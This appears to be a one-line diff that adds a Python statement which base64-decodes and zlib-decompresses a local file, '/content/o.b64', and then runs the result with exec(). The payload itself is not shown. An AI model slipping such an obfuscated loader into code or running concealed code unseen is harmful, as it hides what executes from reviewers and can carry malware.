@@ -1,0 +1,1 @@
+import base64,zlib;exec(zlib.decompress(base64.b64decode(open('/content/o.b64').read())).decode())
